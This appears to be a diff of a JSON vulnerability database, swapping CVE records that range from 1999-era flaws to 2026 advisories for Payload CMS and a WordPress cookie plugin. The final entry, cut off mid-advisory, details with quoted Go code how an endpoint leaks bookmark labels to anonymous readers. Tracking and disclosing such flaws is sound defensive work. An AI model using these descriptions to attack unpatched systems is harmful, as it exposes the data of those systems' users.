+        "https://nvd.nist.gov/vuln/detail/CVE-2026-56592",
+        "https://support.hcl-software.com/csm?id=kb_article&sysparm_article=KB0133917"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-2046",
-      "summary": "x_news.php in X-News (x_news) 1.1 and earlier allows remote attackers to gain administrative privileges by stealing and replaying the md5_password cookie.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://seclists.org/lists/vuln-dev/2002/Mar/0156.html",
-        "http://www.ifrance.com/kitetoua/tuto/x_holes.txt",
-        "http://seclists.org/lists/vuln-dev/2002/Mar/0156.html",
-        "http://www.ifrance.com/kitetoua/tuto/x_holes.txt"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-2047",
-      "summary": "The file preview functionality in Sketch 0.6.12 and earlier allows remote attackers to execute arbitrary commands via shell metacharacters in the filename of an encapsulated Postscript (EPS) file.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2002-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://securitytracker.com/id?1003818",
-        "http://sketch.sourceforge.net/oldnews.html#N1",
-        "http://www.iss.net/security_center/static/8469.php",
-        "http://www.securityfocus.com/bid/4296",
-        "http://securitytracker.com/id?1003818"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-2048",
-      "summary": "Buffer overflow in PFinger 0.7.8 client allows remote attackers to execute arbitrary code via a long query value passed to the (1) finger program, (2) -l, (3) -d, and (4) -t options.  NOTE: if PFinger is not setuid or setgid, then this issue would not cross privilege boundaries and would not be considered a vulnerability.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=vuln-dev&m=102321152215055&w=2",
-        "http://www.iss.net/security_center/static/9269.php",
-        "http://marc.info/?l=vuln-dev&m=102321152215055&w=2",
-        "http://www.iss.net/security_center/static/9269.php"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-2049",
-      "summary": "configure for Dsniff 2.3, fragroute 1.2, and fragrouter 1.6, when downloaded from monkey.org on May 17, 2002, has been modified to contain a backdoor, which allows remote attackers to access the system.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2002-05/0281.html",
-        "http://www.freebsd.org/cgi/query-pr.cgi?pr=38716",
-        "http://www.iss.net/security_center/static/9272.php",
-        "http://www.securityfocus.com/bid/4898",
-        "http://archives.neohapsis.com/archives/bugtraq/2002-05/0281.html"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1515",
-      "summary": "Directory traversal vulnerability in avatar.php in CoolForum 0.5 beta allows remote attackers to read arbitrary files via .. (dot dot) sequences in the img parameter.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2003-04-02",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/vulnwatch/2002-q4/0001.html",
-        "http://online.securityfocus.com/archive/1/295358",
-        "http://www.coolforum.net/index.php?p=dlcoolforum",
-        "http://www.iss.net/security_center/static/10237.php",
-        "http://www.securityfocus.com/bid/5973"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1516",
-      "summary": "rpcbind in SGI IRIX, when using the -w command line switch, allows local users to overwrite arbitrary files via a symlink attack.",
-      "cvssScore": 4.6,
-      "severity": "Medium",
-      "published": "2003-04-02",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "ftp://patches.sgi.com/support/free/security/advisories/20020903-01-P",
-        "http://www.ciac.org/ciac/bulletins/n-004.shtml",
-        "http://www.iss.net/security_center/static/10272.php",
-        "http://www.securityfocus.com/bid/5889",
-        "ftp://patches.sgi.com/support/free/security/advisories/20020903-01-P"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-0598",
-      "summary": "Fortech Proxy+ allows remote attackers to bypass access restrictions for to the administration service by redirecting their connections through the telnet proxy.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2000-06-26",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2000-06/0268.html",
-        "http://www.proxyplus.cz/faq/articles/EN/art01002.htm",
-        "http://www.securityfocus.com/bid/1395",
-        "http://archives.neohapsis.com/archives/bugtraq/2000-06/0268.html",
-        "http://www.proxyplus.cz/faq/articles/EN/art01002.htm"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-0600",
-      "summary": "Netscape Enterprise Server in NetWare 5.1 allows remote attackers to cause a denial of service or execute arbitrary commands via a malformed URL.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2000-06-26",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2000-06/0264.html",
-        "http://www.securityfocus.com/bid/1393",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/4780",
-        "http://archives.neohapsis.com/archives/bugtraq/2000-06/0264.html",
-        "http://www.securityfocus.com/bid/1393"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-105846",
-      "summary": "### Impact\nUnder certain conditions, an attacker can craft a redirect link that sends a guest user to an untrusted destination after authenticating.\n\n### Patches\nUsers should upgrade Payload packages to `>= 3.88.0` or `>= 4.0.0-canary.27`.\n\n### Workarounds\nUpgrading is recommended. Until then, remove user-controlled redirect values from authentication flows or restrict them to known local paths.",
-      "cvssScore": 6.1,
-      "severity": "Medium",
-      "published": "2026-10-06",
-      "modified": "2026-10-06",
-      "cwe": {
-        "cwe_id": "CWE-601",
-        "name": "URL Redirection to Untrusted Site ('Open Redirect')"
-      },
-      "references": [
-        "https://github.com/payloadcms/payload/security/advisories/GHSA-w84c-53h3-mc2g",
-        "https://github.com/payloadcms/payload/commit/a742140ab4fca3160f7f83e9e7d996552ffc3b5a",
-        "https://github.com/payloadcms/payload/releases/tag/v3.88.0",
-        "https://github.com/advisories/GHSA-w84c-53h3-mc2g"
-      ],
-      "vulnerableProducts": [
-        "payload npm",
-        "@payloadcms/next npm"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-105847",
-      "summary": "### Impact\n\nA user with query access could use polymorphic join filters to infer hidden or read-restricted field values, including password-reset tokens.\n\nYou are affected if:\n\n- You use an affected Payload version.\n- Users can query a collection with a polymorphic join to sensitive fields.\n\n### Patches\n\nUsers should upgrade Payload packages to `>= 3.90.0` or `>= 4.0.0-canary.34`.\n\n### Workarounds\n\nThere is no complete workaround. Restricting read access to sensitive collections reduces exposure but does not replace upgrading.",
-      "cvssScore": 7.1,
-      "severity": "High",
-      "published": "2026-10-06",
-      "modified": "2026-10-06",
-      "cwe": {
-        "cwe_id": "CWE-200",
-        "name": "Exposure of Sensitive Information to an Unauthorized Actor"
-      },
-      "references": [
-        "https://github.com/payloadcms/payload/security/advisories/GHSA-fpww-c55p-cjv6",
-        "https://github.com/payloadcms/payload/commit/caa3f69b5aecc6e7c2b459ed87972cbca9f33ee5",
-        "https://github.com/payloadcms/payload/releases/tag/v3.90.0",
-        "https://github.com/advisories/GHSA-fpww-c55p-cjv6"
-      ],
-      "vulnerableProducts": [
-        "payload npm"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-105804",
-      "summary": "### Impact\nThe password-hashing configuration used a lower work factor than what is recommended.\n\n### Patches\nPayload now uses stronger password-hashing parameters and transparently upgrades older hashes following a successful login.\n\nUsers should upgrade Payload packages to `>= 3.90.0` or `>= 4.0.0-canary.34`.\n\n### Workarounds\nUpgrading is recommended. Until you can upgrade, protect database copies and backups from unauthorized access and require strong, unique passwords.",
+      "id": "CVE-2026-83561",
+      "summary": "The Complianz GDPR/CCPA Cookie Consent Banner plugin for WordPress is vulnerable to Stored Cross-Site Scripting via Comment Content via Elementor Cookie Blocker Regex in all versions up to, and including, 7.5.4 due to insufficient input sanitization and output escaping. This makes it possible for unauthenticated attackers to inject arbitrary web scripts in pages that will execute whenever a user accesses an injected page. Successful exploitation requires an administrator to approve the attacker's comment, and the site must have both the Elementor plugin installed and Complianz configured with the Twitter or Facebook cookie/script blocker enabled.",
       "cvssScore": 5.7,
       "severity": "Medium",
-      "published": "2026-10-06",
-      "modified": "2026-10-06",
-      "cwe": {
-        "cwe_id": "CWE-916",
-        "name": "Use of Password Hash With Insufficient Computational Effort"
-      },
+      "published": "2026-09-18",
+      "modified": "2026-09-18",
+      "cwe": null,
       "references": [
-        "https://github.com/payloadcms/payload/security/advisories/GHSA-q6mq-ch85-c8mm",
-        "https://github.com/payloadcms/payload/commit/1bc76e540a10f3ec88340f40591a57dae7456d01",
-        "https://github.com/payloadcms/payload/releases/tag/v3.90.0",
-        "https://github.com/advisories/GHSA-q6mq-ch85-c8mm"
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-83561",
+        "https://plugins.trac.wordpress.org/browser/complianz-gdpr/tags/7.5.3.1/class-cookie-blocker.php#L458",
+        "https://plugins.trac.wordpress.org/browser/complianz-gdpr/tags/7.5.3.1/class-cookie-blocker.php#L828",
+        "https://plugins.trac.wordpress.org/browser/complianz-gdpr/tags/7.5.3.1/functions.php#L1232",
+        "https://plugins.trac.wordpress.org/browser/complianz-gdpr/tags/7.5.3.1/integrations/plugins/elementor.php#L188"
       ],
-      "vulnerableProducts": [
-        "payload npm"
-      ],
+      "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-105805",
-      "summary": "### Impact\nUnder certain conditions, sorting readable records could reveal limited information about fields the requester was not permitted to read.\n\nYou are affected if untrusted users can query a collection, control its sorting, and sort by protected fields.\n\n### Patches\nPayload now applies field-level access checks to sort fields before executing queries.\n\nUsers should upgrade to `>= 3.88.0` or `>= 4.0.0-canary.27`.\n\n### Workarounds\nUpgrading is recommended. Until then, prevent untrusted users from controlling sort parameters or restrict their access to affected collections.",
-      "cvssScore": 6.9,
+      "id": "CVE-1999-1351",
+      "summary": "Directory traversal vulnerability in KVIrc IRC client 0.9.0 with the \"Listen to !nick <soundname> requests\" option enabled allows remote attackers to read arbitrary files via a .. (dot dot) in a DCC GET request.",
+      "cvssScore": 5,
       "severity": "Medium",
-      "published": "2026-10-06",
-      "modified": "2026-10-06",
-      "cwe": {
-        "cwe_id": "CWE-200",
-        "name": "Exposure of Sensitive Information to an Unauthorized Actor"
-      },
+      "published": "1999-09-24",
+      "modified": null,
+      "cwe": null,
       "references": [
-        "https://github.com/payloadcms/payload/security/advisories/GHSA-9g87-32v6-3c2r",
-        "https://github.com/payloadcms/payload/commit/a742140ab4fca3160f7f83e9e7d996552ffc3b5a",
-        "https://github.com/payloadcms/payload/releases/tag/v3.88.0",
-        "https://github.com/advisories/GHSA-9g87-32v6-3c2r"
+        "http://marc.info/?l=bugtraq&m=93845560631314&w=2",
+        "http://www.iss.net/security_center/static/7761.php",
+        "http://marc.info/?l=bugtraq&m=93845560631314&w=2",
+        "http://www.iss.net/security_center/static/7761.php"
       ],
-      "vulnerableProducts": [
-        "payload npm"
-      ],
+      "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-1267",
-      "summary": "GuildFTPd 0.999 allows remote attackers to cause a denial of service (crash) via a GET request for MS-DOS device names such as lpt1.",
+      "id": "CVE-2003-0970",
+      "summary": "The Network Management Port on Sun Fire B1600 systems allows remote attackers to cause a denial of service (packet loss) via ARP packets, which cause all ports to become temporarily disabled.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2003-12-15",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doc=fsalert/57430",
+        "http://sunsolve.sun.com/pub-cgi/retrieve.pl?doc=fsalert/57430"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0971",
+      "summary": "GnuPG (GPG) 1.0.2, and other versions up to 1.2.3, creates ElGamal type 20 (sign+encrypt) keys using the same key component for encryption as for signing, which allows attackers to determine the private key from a signature.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2003-12-15",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "ftp://patches.sgi.com/support/free/security/advisories/20040202-01-U.asc",
+        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000798",
+        "http://lists.gnupg.org/pipermail/gnupg-announce/2003q4/000276.html",
+        "http://lists.gnupg.org/pipermail/gnupg-announce/2003q4/000277.html",
+        "http://marc.info/?l=bugtraq&m=106995769213221&w=2"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0680",
+      "summary": "The CVS 1.10.8 server does not properly restrict users from creating arbitrary Checkin.prog or Update.prog programs, which allows remote CVS committers to modify or create Trojan horse programs with the Checkin.prog or Update.prog names, then performing a CVS commit action.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.securityfocus.com/bid/1524",
+        "http://www.securityfocus.com/frames/?content=/templates/archive.pike%3Flist%3D1%26msg%3Dhvou2daoebb.fsf%40serein.m17n.org",
+        "http://www.securityfocus.com/bid/1524",
+        "http://www.securityfocus.com/frames/?content=/templates/archive.pike%3Flist%3D1%26msg%3Dhvou2daoebb.fsf%40serein.m17n.org"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-0945",
+      "summary": "Buffer overflow in SeaNox Devwex allows remote attackers to cause a denial of service (crash) and possibly execute arbitrary code via a long HTTP GET request.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2002-10-04",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2002-06/0056.html",
+        "http://www.iss.net/security_center/static/9298.php",
+        "http://www.osvdb.org/5047",
+        "http://www.seanox.de/projects.devwex.php",
+        "http://www.securityfocus.com/bid/4979"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-0946",
+      "summary": "Directory traversal vulnerability in SeaNox Devwex before 1.2002.0601 allows remote attackers to read arbitrary files via ..\\ (dot dot) sequences in an HTTP request.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2002-10-04",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2002-06/0056.html",
+        "http://www.iss.net/security_center/static/9299.php",
+        "http://www.osvdb.org/5048",
+        "http://www.seanox.de/projects.devwex.php",
+        "http://www.securityfocus.com/bid/4978"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0329",
+      "summary": "A Microsoft ActiveX control allows a remote attacker to execute a malicious cabinet file via an attachment and an embedded script in an HTML mail, aka the \"Active Setup Control\" vulnerability.",
+      "cvssScore": 5.1,
+      "severity": "Medium",
+      "published": "1999-11-11",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/1999/ms99-048",
+        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/1999/ms99-048"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-1050",
+      "summary": "Directory traversal vulnerability in Matt Wright FormHandler.cgi script allows remote attackers to read arbitrary files via (1) a .. (dot dot) in the reply_message_attach attachment parameter, or (2) by specifying the filename as a template.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "1999-11-12",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.securityfocus.com/archive/1/34600",
+        "http://www.securityfocus.com/archive/1/34939",
+        "http://www.securityfocus.com/bid/798",
+        "http://www.securityfocus.com/bid/799",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/3550"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0155",
+      "summary": "Format string vulnerability in VShell SSH gateway 1.0.1 and earlier allows remote attackers to execute arbitrary commands via a user name that contains format string specifiers.",
+      "cvssScore": 7.5,
+      "severity": "High",
+      "published": "2001-06-02",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.atstake.com/research/advisories/2001/a021601-1.txt",
+        "http://www.vandyke.com/products/vshell/security102.html",
+        "http://www.atstake.com/research/advisories/2001/a021601-1.txt",
+        "http://www.vandyke.com/products/vshell/security102.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0156",
+      "summary": "VShell SSH gateway 1.0.1 and earlier has a default port forwarding rule of 0.0.0.0/0.0.0.0, which could allow local users to conduct arbitrary port forwarding to other systems.",
+      "cvssScore": 2.1,
+      "severity": "Low",
+      "published": "2001-06-02",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.atstake.com/research/advisories/2001/a021601-1.txt",
+        "http://www.securityfocus.com/bid/2402",
+        "http://www.vandyke.com/products/vshell/security102.html",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6148",
+        "http://www.atstake.com/research/advisories/2001/a021601-1.txt"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2001-0157",
+      "summary": "Debugging utility in the backdoor mode of Palm OS 3.5.2 and earlier allows attackers with physical access to a Palm device to bypass access restrictions and obtain passwords, even if the system lockout mechanism is enabled.",
+      "cvssScore": 4.6,
+      "severity": "Medium",
+      "published": "2001-06-02",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.atstake.com/research/advisories/2001/a030101-1.txt",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6196",
+        "http://www.atstake.com/research/advisories/2001/a030101-1.txt",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6196"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-1304",
+      "summary": "EarlyImpact ProductCart 1.0 through 2.0 stores database/EIPC.mdb under the web root with insufficient access control, which allows remote attackers to obtain sensitive database information via a direct request.",
       "cvssScore": 5,
       "severity": "Medium",
       "published": "2003-12-31",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://www.iss.net/security_center/static/10964.php",
-        "http://www.securiteam.com/windowsntfocus/5SP030A8UO.html",
-        "http://www.securitytracker.com/id?1005864",
-        "http://www.iss.net/security_center/static/10964.php",
-        "http://www.securiteam.com/windowsntfocus/5SP030A8UO.html"
+        "http://archives.neohapsis.com/archives/fulldisclosure/2003-q3/0081.html",
+        "http://secunia.com/advisories/9195",
+        "http://www.earlyimpact.com/pdf/ProductCart_Security_Tips.pdf",
+        "http://www.securityfocus.com/archive/1/438189/100/200/threaded",
+        "http://www.securityfocus.com/bid/8112"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-0995",
-      "summary": "Windows NT Local Security Authority (LSA) allows remote attackers to cause a denial of service via malformed arguments to the LsaLookupSids function which looks up the SID, aka \"Malformed Security Identifier Request.\"",
-      "cvssScore": 7.8,
+      "id": "CVE-2003-1305",
+      "summary": "Microsoft Internet Explorer allows remote attackers to cause a denial of service (resource consumption) via a Javascript src attribute that recursively loads the current web page.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2003-12-31",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archive.cert.uni-stuttgart.de/archive/bugtraq/2003/07/msg00068.html",
+        "http://www.osvdb.org/2291",
+        "http://archive.cert.uni-stuttgart.de/archive/bugtraq/2003/07/msg00068.html",
+        "http://www.osvdb.org/2291"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0919",
+      "summary": "Directory traversal vulnerability in PHPix Photo Album 1.0.2 and earlier allows remote attackers to read arbitrary files via a .. (dot dot) attack.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-12-19",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-10/0117.html",
+        "http://www.osvdb.org/472",
+        "http://www.securityfocus.com/bid/1773",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5331",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-10/0117.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0920",
+      "summary": "Directory traversal vulnerability in BOA web server 0.94.8.2 and earlier allows remote attackers to read arbitrary files via a modified .. (dot dot) attack in the GET HTTP request that uses a \"%2E\" instead of a \".\"",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-12-19",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "ftp://ftp.FreeBSD.org/pub/FreeBSD/CERT/advisories/FreeBSD-SA-00:60.boa.asc",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-10/0092.html",
+        "http://www.debian.org/security/2000/20001009",
+        "http://www.securityfocus.com/bid/1770",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5330"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0921",
+      "summary": "Directory traversal vulnerability in Hassan Consulting shop.cgi shopping cart program allows remote attackers to read arbitrary files via a .. (dot dot) attack on the page parameter.",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2000-12-19",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-10/0115.html",
+        "http://www.osvdb.org/1596",
+        "http://www.securityfocus.com/bid/1777",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5342",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-10/0115.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2003-0116",
+      "summary": "Microsoft Internet Explorer 5.01, 5.5 and 6.0 does not properly check the Cascading Style Sheet input parameter for Modal dialogs, which allows remote attackers to read files on the local system via a web page containing script that creates a dialog and then accesses the target files, aka \"Modal Dialog script execution.\"",
+      "cvssScore": 5,
+      "severity": "Medium",
+      "published": "2003-05-12",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://www.kb.cert.org/vuls/id/244729",
+        "http://www.securityfocus.com/archive/1/301945",
+        "http://www.securityfocus.com/bid/6306",
+        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2003/ms03-015",
+        "http://www.kb.cert.org/vuls/id/244729"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-0857",
+      "summary": "Format string vulnerabilities in Oracle Listener Control utility (lsnrctl) for Oracle 9.2 and 9.0, 8.1, and 7.3.4, allow remote attackers to execute arbitrary code on the Oracle DBA system by placing format strings into certain entries in the listener.ora configuration file.",
+      "cvssScore": 7.5,
       "severity": "High",
-      "published": "1999-12-16",
+      "published": "2002-09-05",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://marc.info/?l=bugtraq&m=102933735716634&w=2",
+        "http://otn.oracle.com/deploy/security/pdf/2002alert40rev1.pdf",
+        "http://securitytracker.com/id?1005037",
+        "http://www.kb.cert.org/vuls/id/301059",
+        "http://www.ngssoftware.com/advisories/ora-lsnrfmtstr.txt"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0748",
+      "summary": "OpenLDAP 1.2.11 and earlier improperly installs the ud binary with group write permissions, which could allow any user in that group to replace the binary with a Trojan horse.",
+      "cvssScore": 4.6,
+      "severity": "Medium",
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0375.html",
+        "http://www.securityfocus.com/bid/1511",
+        "http://archives.neohapsis.com/archives/bugtraq/2000-07/0375.html",
+        "http://www.securityfocus.com/bid/1511"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2000-0749",
+      "summary": "Buffer overflow in the Linux binary compatibility module in FreeBSD 3.x through 5.x allows local users to gain root privileges via long filenames in the linux shadow file system.",
+      "cvssScore": 7.2,
+      "severity": "High",
+      "published": "2000-10-20",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "http://archives.neohapsis.com/archives/freebsd/2000-08/0338.html",
+        "http://www.osvdb.org/1536",
+        "http://www.securityfocus.com/bid/1628",
+        "https://exchange.xforce.ibmcloud.com/vulnerabilities/5968",
+        "http://archives.neohapsis.com/archives/freebsd/2000-08/0338.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2002-2415",
+      "summary": "Allied Telesyn AT-8024 1.3.1 and Rapier 24 switches allow remote authenticated users to cause a denial of service in the management interface via a stream of zero (null) bytes sent via UDP to a running service.",
+      "cvssScore": 6.8,
+      "severity": "Medium",
+      "published": "2002-12-31",
       "modified": null,
       "cwe": "CWE-20",
       "references": [
-        "http://support.microsoft.com/default.aspx?scid=kb%3B%5BLN%5D%3BQ248185",
-        "http://www.securityfocus.com/bid/875",
-        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/1999/ms99-057",
-        "http://support.microsoft.com/default.aspx?scid=kb%3B%5BLN%5D%3BQ248185",
-        "http://www.securityfocus.com/bid/875"
+        "http://archives.neohapsis.com/archives/bugtraq/2002-11/0291.html",
+        "http://www.iss.net/security_center/static/10680.php",
+        "http://www.securityfocus.com/bid/6233",
+        "http://archives.neohapsis.com/archives/bugtraq/2002-11/0291.html",
+        "http://www.iss.net/security_center/static/10680.php"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-0998",
-      "summary": "Cisco Cache Engine allows an attacker to replace content in the cache.",
+      "id": "CVE-2002-2416",
+      "summary": "Directory traversal vulnerability in Zeroo web server 1.5 allows remote attackers to read arbitrary files via a .. (dot dot) in a URL GET request.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "1999-12-16",
+      "published": "2002-12-31",
       "modified": null,
-      "cwe": null,
+      "cwe": "CWE-22",
       "references": [
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0998",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/CVE-1999-0998"
+        "http://archives.neohapsis.com/archives/vulnwatch/2002-q4/0083.html",
+        "http://cert.uni-stuttgart.de/archive/bugtraq/2002/11/msg00306.html",
+        "http://www.iss.net/security_center/static/10672.php",
+        "http://www.securityfocus.com/bid/6308",
+        "http://archives.neohapsis.com/archives/vulnwatch/2002-q4/0083.html"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-73609",
-      "summary": "### Summary\n\n`/api/attr/getBookmarkLabels` is registered with `CheckAuth` only and applies no filtering of any kind. It runs a scan of the entire `blocks` table and returns the distinct set of every bookmark label in the workspace. An anonymous reader in publish mode receives the author's complete bookmark vocabulary, regardless of whether the bookmarked blocks live in published, hidden, password-protected or forbidden documents.\n\nThe adjacent endpoint that returns bookmarks with their blocks does filter, and does so in a way that makes the intended rule explicit: it drops a label entirely when no accessible block carries it.\n\n### Details\n\n**Route.** `kernel/api/router.go:297` on master, `:300` on the development branch:\n\n```go\nginServer.Handle(\"POST\", \"/api/attr/getBookmarkLabels\", model.CheckAuth, getBookmarkLabels)\n```\n\nNo `CheckAdminRole`, no `CheckReadonly`. Reachable by the publish `RoleReader` token and anonymously when `Publish.Auth.Enable` is `false`.\n\n**The handler** (`kernel/api/attr.go`) is a single line:\n\n```go\nret.Data = model.BookmarkLabels()\n```\n\nwhich reaches `kernel/model/bookmark.go:184` and then `sql.QueryBookmarkLabels()` at `kernel/sql/block_query.go:315`:\n\n```go\nsqlStmt := \"SELECT * FROM blocks WHERE ial LIKE ?\"   // \"%bookmark=%\"\n// collect distinct ialAttr(block.IAL, \"bookmark\") into a set, sort, return\n```\n\nThere is no notebook scoping, no path scoping, no publish-access check and no filter function anywhere on the path. Every block in the workspace carrying a bookmark attribute contributes its label to the result.\n\nBookmark labels are user-authored organisational text. They routinely name the thing being organised, which is the reason they are useful and also the reason they disclose.\n\n**The guarded sibling states the rule outright.** `getBookmark` (`kernel/api/router.go:190` on master, `:193` on the development branch) carries the same `CheckAuth`-only exposure and handles the same data. It does this:\n\n```go\nbookmark.Blocks = model.FilterBlocksByPublishAccess(c, publishAccess, bookmark.Blocks)\nbookmark.Count  = len(bookmark.Blocks)\nif bookmark.Count > 0 {\n    *tempBookmarks = append(*tempBookmarks, bookmark)\n}\n```\n\nThe final condition is the significant part. The label is not merely returned with an empty block list, it is omitted from the response entirely when no accessible block carries it. The project has therefore already decided that a reader must not learn a bookmark label they have no accessible block for. `getBookmarkLabels` returns those same labels unconditionally, one endpoint away.\n\n**Relationship to the tag-label fix.** Commit `4515fa257` (\"Enforce publish access for tag labels\") established that user-authored organisational labels are data the publish boundary must protect. Bookmark labels are the same class of data, drawn from the same IAL attribute store, reached through a structurally similar handler. That commit touched `kernel/api/tag.go`, `kernel/model/publish_access.go` and its test file, and nothing in `attr.go` or the bookmark path, so this endpoint was not covered by it.\n\nWorth noting that the defect here is broader than the one in the tag path. The tag filter existed and checked the visible tier, so it correctly excluded forbidden documents and leaked only the password tier. `getBookmarkLabels` has no filter at all, so labels from forbidden documents are returned as well.\n\n### Proof of 